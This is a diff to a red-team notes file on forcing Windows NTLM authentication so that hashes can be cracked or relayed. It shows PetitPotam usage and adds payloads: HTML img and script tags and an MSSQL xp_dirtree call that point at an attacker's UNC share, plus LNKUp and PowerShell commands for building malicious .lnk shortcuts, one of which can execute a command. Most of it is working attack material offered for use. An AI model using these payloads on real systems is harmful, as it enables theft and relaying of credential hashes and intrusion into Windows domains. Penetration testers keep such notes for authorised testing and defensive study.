@@ -1,8 +1,8 @@
 * Run responder/Inveigh/NTLMrelayx etc on another host, and then coerce authentication
-** Crack NTLM hashes
-** Relay NTLM hashes to SMB
-** Relay NTLM hashes to LDAP
-** Relay NTLM to Web (ADCS etc)
+    * Crack NTLM hashes
+    * Relay NTLM hashes to SMB
+    * Relay NTLM hashes to LDAP
+    * Relay NTLM to Web (ADCS etc)
 
 # MS-EFSR (PetitPotam)
 
@@ -43,3 +43,48 @@ https://github.com/p0dalirius/Coercer
 ``python3 PetitPotam.py -d <domain> -u <username> -p <password> <attacker>@80/AAAA <target>`
 
 * It seemed to work best using FQDN for attacker 
+
+# Email/HTML documents
+
+* Send an email with a link to the server
+* Use an image, or SCRIPT inside an email/HTML file
+
+```
+<img src="\\xxx.xxx.xxx.xxx\image.png height="1" width="1">
+<script>language='javascript' src="\\xxx.xxx.xxx.xxx\pwnd\pwnd.js"</script>
+```
+
+# MSSQL
+
+```
+EXEC master.sys.xp_dirtree '\\xxx.xxx.xxx.xxx\pwnd',1,1
+```
+
+# Windows Shortcuts
+
+## .lnk
+
+- Place the file on an SMB share
+
+- Make with LNKUp https://github.com/Plazmaz/LNKUp
+
+```
+lnkup.py --host <host> --type ntlm --output evil.lnk
+lnkup.py --host <host>--type ntlm --output evil.lnk --execute "<windows command to execute>"
+```
+
+- Make with PowerShell
+
+```
+$link = New-Object -ComObject WScript.Shell
+$shortcut = $link.CreateShortcut("<\\path\shortcut.lnk>")
+$shortcut.WindowStyle = 1
+$shortcut.IconLocation = "<path to icon>"
+$shortcut.Save()
+```
+
+
+
+
+
+
